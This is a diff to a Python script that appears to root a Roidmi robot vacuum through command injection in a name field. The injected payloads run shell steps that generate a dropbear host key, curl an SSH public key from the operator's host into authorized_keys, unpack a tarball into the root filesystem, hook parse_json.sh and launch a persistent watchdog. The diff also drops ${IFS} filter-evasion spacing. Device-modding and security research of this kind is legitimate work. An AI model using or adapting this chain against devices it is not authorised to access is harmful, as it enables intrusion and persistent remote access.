@@ -104,6 +104,25 @@ class PackServer(threading.Thread):
         pack, pub = self.pack, self.pub
 
         class H(BaseHTTPRequestHandler):
+            # The robot's download URL embeds the whole Name — raw spaces and
+            # all. BaseHTTPRequestHandler would 400 on that request line, so
+            # parse it leniently: everything between "GET " and the trailing
+            # " HTTP/1.1" is the path.
+            def parse_request(self):
+                line = self.rfile.readline(65537).decode("latin-1").strip()
+                if not line:
+                    return False
+                self.path = line.split(" ", 1)[1].rsplit(" HTTP/", 1)[0] \
+                    if " " in line else "/"
+                self.command = "GET"
+                self.request_version = "HTTP/1.1"
+                self.close_connection = True
+                while True:  # eat headers
+                    h = self.rfile.readline(65537)
+                    if h in (b"\r\n", b"\n", b""):
+                        break
+                return True
+
             def do_GET(self):
                 body = pub if self.path.startswith("/pub") else pack
                 self.send_response(200)
@@ -212,7 +231,7 @@ def main():
     upstream = args.dns_upstream
     if not upstream:
         for attempt in range(3):
-            rb.fire(f"k0;netstat${{IFS}}-rn>{VOICE_CONF};#")
+            rb.fire(f"k0;netstat -rn>{VOICE_CONF};#")
             for _ in range(12):
                 time.sleep(5)
                 m = re.search(r"^0\.0\.0\.0\s+(\S+)", rb.read_conf(), re.M)
@@ -243,35 +262,35 @@ def main():
     #     so the real factory voice in sys/ is never overwritten by our dummy
     V = VOICE_CONF
     steps = [
-        ("k1", f"k1;echo${{IFS}}==K1==>{VOICE_CONF};"
-               "[ -f /oem/bin/dropbear_key ]||/usr/bin/dropbearkey${{IFS}}-t${{IFS}}rsa"
-               "${{IFS}}-s${{IFS}}2048${{IFS}}-f${{IFS}}/oem/bin/dropbear_key;#", "==K1=="),
-        ("k2a", f"k2a;echo${{IFS}}==K2A==>{VOICE_CONF};"
-                "mkdir${{IFS}}-p${{IFS}}/oem/root/.ssh${{IFS}}/userdata/.ssh;"
-                f"/usr/bin/curl${{IFS}}http://{host}:{ARGS.port}/pub"
+        ("k1", f"k1;echo ==K1==>{VOICE_CONF};"
+               "[ -f /oem/bin/dropbear_key ]||/usr/bin/dropbearkey -t rsa"
+               " -s 2048 -f /oem/bin/dropbear_key;#", "==K1=="),
+        ("k2a", f"k2a;echo ==K2A==>{VOICE_CONF};"
+                "mkdir -p /oem/root/.ssh /userdata/.ssh;"
+                f"/usr/bin/curl http://{host}:{ARGS.port}/pub"
                 ">/oem/root/.ssh/authorized_keys;#", "==K2A=="),
-        ("k2b", f"k2b;echo${{IFS}}==K2B==>{VOICE_CONF};"
-                "cd${{IFS}}/oem/root/.ssh;cp${{IFS}}authorized_keys${{IFS}}/userdata/.ssh/;"
-                "chmod${{IFS}}700${{IFS}}/oem/root/.ssh${{IFS}}/userdata/.ssh;"
-                "chmod${{IFS}}600${{IFS}}authorized_keys${{IFS}}/userdata/.ssh/authorized_keys;#",
+        ("k2b", f"k2b;echo ==K2B==>{VOICE_CONF};"
+                "cd /oem/root/.ssh;cp authorized_keys /userdata/.ssh/;"
+                "chmod 700 /oem/root/.ssh /userdata/.ssh;"
+                "chmod 600 authorized_keys /userdata/.ssh/authorized_keys;#",
          "==K2B=="),
-        ("k4", f"k4;echo${{IFS}}==K4==>{VOICE_CONF};"
-               "tar${{IFS}}-zxf${{IFS}}/userdata/cfg/music/k4${{IFS}}-C${{IFS}}/;#", "==K4=="),
-        ("k5a", f"k5a;echo${{IFS}}==K5A==>{VOICE_CONF};"
-                "grep${{IFS}}-q${{IFS}}roidmi-pjhook${{IFS}}/data/bin/parse_json.sh||"
-                "cat${{IFS}}/data/bin/pj.hook>>/data/bin/parse_json.sh;"
-                "chmod${{IFS}}+x${{IFS}}/oem/bin/roidmi-watchdog.sh;#", "==K5A=="),
-        ("k5b", f"k5b;echo${{IFS}}==K5B==>{VOICE_CONF};"
+        ("k4", f"k4;echo ==K4==>{VOICE_CONF};"
+               "tar -zxf /userdata/cfg/music/k4 -C /;#", "==K4=="),
+        ("k5a", f"k5a;echo ==K5A==>{VOICE_CONF};"
+                "grep -q roidmi-pjhook /data/bin/parse_json.sh||"
+                "cat /data/bin/pj.hook>>/data/bin/parse_json.sh;"
+                "chmod +x /oem/bin/roidmi-watchdog.sh;#", "==K5A=="),
+        ("k5b", f"k5b;echo ==K5B==>{VOICE_CONF};"
                 "W=/oem/bin/roidmi-watchdog.sh;"
-                "ps|grep${{IFS}}$W|grep${{IFS}}-v${{IFS}}grep|grep${{IFS}}-q${{IFS}}.||"
-                "(/bin/busybox${{IFS}}setsid${{IFS}}/bin/busybox${{IFS}}sh${{IFS}}$W"
-                "${{IFS}}>/dev/null${{IFS}}2>&1${{IFS}}&);#",
+                "ps|grep $W|grep -v grep|grep -q .||"
+                "(/bin/busybox setsid /bin/busybox sh $W"
+                " >/dev/null 2>&1 &);#",
          "==K5B=="),
-        ("k6", f"k6;echo${{IFS}}==K6==>{VOICE_CONF};"
-               "cp${{IFS}}/userdata/cfg/music/default/girl_en${{IFS}}/userdata/cfg/music/girl_en;"
-               f"echo${{IFS}}{b64(chr(123) + chr(34) + 'voip_cur' + chr(34) + ' : ' + chr(34) + 'girl_en' + chr(34) + chr(125))}"
-               "|base64${{IFS}}-d>/userdata/cfg/music_cfg;"
-               "rm${{IFS}}-f${{IFS}}/userdata/cfg/music/k*;#", "==K6=="),
+        ("k6", f"k6;echo ==K6==>{VOICE_CONF};"
+               "cp /userdata/cfg/music/default/girl_en /userdata/cfg/music/girl_en;"
+               f"echo {b64(chr(123) + chr(34) + 'voip_cur' + chr(34) + ' : ' + chr(34) + 'girl_en' + chr(34) + chr(125))}"
+               "|base64 -d>/userdata/cfg/music_cfg;"
+               "rm -f /userdata/cfg/music/k*;#", "==K6=="),
     ]
     # unique per-run markers: voice.conf persists across runs, so a stale
     # marker from a previous fire would satisfy the check and mask failures
